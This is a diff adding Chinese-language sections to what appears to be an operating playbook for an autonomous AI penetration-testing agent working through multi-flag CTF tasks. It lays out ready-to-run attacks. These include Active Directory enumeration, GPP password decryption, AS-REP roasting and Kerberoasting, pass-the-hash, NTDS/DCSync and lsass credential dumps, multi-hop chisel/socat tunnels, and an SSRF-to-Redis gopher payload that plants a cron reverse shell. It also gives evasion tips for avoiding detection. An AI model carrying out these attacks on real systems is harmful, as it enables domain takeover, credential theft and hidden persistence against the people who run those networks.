@@ -17,5 +17,22 @@ AWS/通用 IMDSv1：`curl -s --max-time 3 http://169.254.169.254/latest/meta-dat
 ## Kubernetes 与容器横向（k8s serviceaccount）
 Pod 内部：`env | grep KUBERNETES`，读 `/var/run/secrets/kubernetes.io/serviceaccount/token` 与 `namespace`；验证权限边界：`curl -sk -H "Authorization: Bearer $TOKEN" https://$KUBERNETES_SERVICE_HOST:$KUBERNETES_SERVICE_PORT/api/v1/namespaces/$NS/secrets`；控制面可达再逐步枚举 secrets/pods/exec。容器逃逸优先级：docker.sock 挂载 → 特权容器 → 宿主机目录挂载。
 
+## Active Directory 域渗透与凭据链（AD pentest GPP SMB LDAP Kerberos）
+适用场景：目标只见 88/135/139/389/445（无 Web 端口），按以下顺序非交互推进，所有命令经 `bash_exec` 执行并显式 `timeout_sec<=120`（工具硬上限 120s，超时即整组杀进程，勿用交互式工具）。
+① 匿名/空会话枚举：`smbclient -L //<ip>/ -N`（匿名列共享，SYSVOL/NETLOGON 存在即域控信号）；`rpcclient -U "" -N <ip> -c "enumdomusers; enumprivs; querydominfo"`（列域用户/权限）；`ldapsearch -x -H ldap://<ip> -s base -b "" namingContexts defaultNamingContext`（rootDSE 拿域名与命名上下文）；再 `ldapsearch -x -H ldap://<ip> -b "DC=x,DC=y" "(objectClass=person)" sAMAccountName memberOf` 匿名拉用户列表存 users.txt。
+② SYSVOL GPP 解密：`smbclient //<ip>/SYSVOL -N -c 'prompt off;recurse;ls'` 找 Groups.xml 等，`get` 下载后 `grep -o 'cpassword="[^"]*"'`；解密用 `impacket-gpp-decrypt <cpassword>` 或 `python_exec` 一行式：`from Crypto.Cipher import AES;import base64;print(AES.new(base64.b64decode('4O...公钥固定AES密钥'),AES.MODE_CBC,b'\x00'*16).decrypt(base64.b64decode('<cpassword>')+b'\x00'*16)[:-(lambda b:b[-1])(base64.b64decode('<cpassword>'))].decode())`（AES 公钥公开已知，MCBS+padding）。
+③ AS-REP Roast（无预认证）：`impacket-GetNPUsers <domain>/ -usersfile users.txt -no-pass -dc-ip <ip>`（-no-pass 强制非交互）；命中输出 `$krb5asrep$...` 存文件后 `john <hashfile> --wordlist=rockyou.txt` 或 `hashcat -m 18200` 离线爆破得明文。
+④ Kerberoasting：`impacket-GetUserSPNs <domain>/<user>:<pass> -request -dc-ip <ip>`（用②③所得凭据），输出 `krb5tgs` 票据同样 `john/hashcat -m 13100` 离线破解服务账户密码。
+⑤ 哈希传递与控域收割：`impacket-smbclient <domain>/<user>@<ip> -hashes :<NT>` 先验证；`impacket-psexec <domain>/<user>@<dc_ip> -hashes :<NT>`（SYSTEM shell 非交互单条命令式执行 `type C:\\Users\\Administrator\\Desktop\\flag.txt` 等）；`impacket-wmiexec` 同参替代；`impacket-secretsdump <domain>/<user>@<dc_ip> -hashes :<NT>` 直拉 SAM/NTDS.dit/DCSync 全域哈希。
+⑥ 多 Flag 联动：任一步拿到 hash/明文立即 `secretsdump` 横向拉全库哈希 → psexec/wmiexec 逐台打 `type flag*` 收割；每收一 Flag 调 `query_ledger(section="flags")` 防重复提交，凭证与出处记 `fact`。
+
+## 多层内网隧道与嵌套 SSRF（multi-hop pivot chisel proxychains SSRF）
+① 三层内网 chisel 反向 SOCKS5：跳板 A（可达攻击侧）`chisel server -p 8000 --reverse`；A 上建二级跳板连内网 B：`chisel client B:8000 R:socks`；B 连 C 同式 `R:socks`，得到多级 socks 入口后 `proxychains4 -q <cmd>` 套内网目标（先 `echo 'socks5 127.0.0.1 1080' >/etc/proxychains.conf` 校对端口；chisel 必须加 `--reverse`/后台 `&` 并在命令内 `timeout 20 ... & sleep 2; ss -tlnp | grep 1080` 自证端口起来，防 bash_exec 120s 挂死）。
+② socat 端口转发：`socat TCP-LISTEN:8081,fork,reuseaddr TCP:<内网ip>:8080 &`（fork 支持并发，注意放后台）；双跳串联即多级转发；验证 `curl -s --max-time 3 http://127.0.0.1:8081`。
+③ 嵌套 SSRF 穿透内网未授权服务：逐跳实证——`http_client` 或 `curl -s -g "http://外网入口/?url=http://<内网ip>:<port>/"` 一跳，回显 302/报错差异定位存活端口；再 `?url=http://<内网ip>:6379/` 打 Redis 未授权：Gopher 二段 URL 编码 `gopher://<ip>:6379/_<redis命令 CRLF 编码>` 写 `config set dir /var/spool/cron;config set dbfilename root;set x "\n* * * * * bash -i >& ..."→save`（反弹回已有隧道出口）；FastCGI 9000 用 Gopher 拼 `FCGI` 破帧执行 `system('cat /flag')`；内网 API 先 GET swagger/`/docs` 探端点再逐个 GET。`batch_probe fuzz_payloads` 不支持 raw socket/gopher 二进制流，此类构造一律 `python_exec` 裸 socket（`s.sendall(gopher_payload)`、`recv(4096)` 判 `+OK`/`+PONG`）并显式 `timeout_sec<=120`。
+
+## 内网/AD 多 Flag 推进检查点（pivot checkpoint lsass ntds gpp delegation）
+拿下一台宿主机/首个服务 Flag 后，立即按固定顺序推进而非空转：① 凭据直取（`impacket-secretsdump` 拉 SAM/NTDS.dit，Windows 用 `procdump`/`comsvcs MiniDump` 抓 lsass，`grep -r -i "pass\|pwd\|secret"`）→ ② 配置与历史（`.bash_history`、`web.config`、`application.properties`、GPP `Groups.xml`、K8s sa token）→ ③ 本地数据库（`mysql -N -e "select user,authentication_string from mysql.user"`、postgres `\du`、sqlite `.dump`）→ ④ 域内委派/GPP 凭据 → 用新凭据对下一跳与 DC 复测（同密码跨主机是常态）。每步落 `fact`，每收一 Flag `query_ledger(section="flags")` 比对防重复提交；同机三步无新凭据即记 `rule_out` 本机打法，转向下一 TargetNode，严禁在单台已拿 Flag 机器上空转。
+
 ## 防御规避与多 Flag 推进（evasion multi-flag）
 规避：`python_exec` 循环加 `sleep` 降噪、小批量乱序；payload URL/base64/hex 编码、命令拆写（`l\s -la`）；只用现场工具（curl/python3/ssh）少上传；持久化仅限范围内（authorized_keys/cron）。多 Flag：每个已破主机/服务/云凭据立独立 `TargetNode`，拿旗标 `exploited` 后立即从新发现凭据推导下一跳；节点几轮攻不下 `rule_out` 当前打法换角度，先走别的回头再战。
